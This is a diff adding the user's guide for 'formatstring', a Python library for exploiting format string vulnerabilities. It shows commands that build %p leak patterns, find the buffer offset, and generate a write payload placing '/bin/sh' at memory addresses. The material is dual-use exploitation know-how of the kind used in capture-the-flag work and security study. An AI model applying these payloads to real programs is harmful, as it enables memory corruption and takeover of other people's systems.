@@ -1,0 +1,55 @@
+# User's guide
+
+This is the user's guide for formatstring, a **python 3** library to help the exploitation of **format string vulnerabilities**.
+
+## Install
+
+The best way to install formatstring is to use pip:
+```bash
+pip install formatstring
+```
+
+On Archlinux, there is also a package on the AUR: ```python-formatstring-git```
+
+## Scripts
+
+The first thing you will need to do when exploiting a format string is to get the offset of your buffer (and the padding if you need one).
+
+Formatstring is here to help you with that. Using ```fmtstr_pattern_create```, you can create a pattern to guess this offset, given the maximum size of your buffer:
+
+```bash
+$ fmtstr_pattern_create 64 
+ABCDEFGH|%1$p|%2$p|%3$p|%4$p|%5$p|%6$p|%7$p|%8$p|%9$p|%10$p
+```
+You can specify the starting offset with ```-s``` (default: 1).
+
+
+Once you got the result, you can give it to ```fmtstr_pattern_offset```:
+```bash
+$ fmtstr_pattern_offset --arch x86_32
+Enter the result of the format string on a pattern given by pattern_create:
+ABCDEFGH|0x3ff|0xf77205a0|0x4|0x4|0x7|0x1b3220|0x43424120|0x47464544|0x31257c48|0x257c7024
+Found buffer at offset 8 with a padding of 3 bytes
+```
+
+You can specify the architecture using ```--arch```. See ```fmtstr_pattern_offset -h``` for more information.
+
+## Payloads
+
+You can generate payloads using the ```formatstring.payloads``` module:
+
+```python
+import sys
+from formatstring import *
+
+settings = PayloadSettings(offset=8, padding=3, arch=x86_32)
+
+p = WritePayload()
+p[0x8049790] = b'/bin/sh\x00'
+p[0x80497a8] = struct.pack('@I', 0x01020304)
+sys.stdout.buffer.write(p.generate(settings))
+```
+
+### formatstring.payloads.PayloadSettings
+
+PayloadSettings is the object holding the settings of your format string vulnerability.
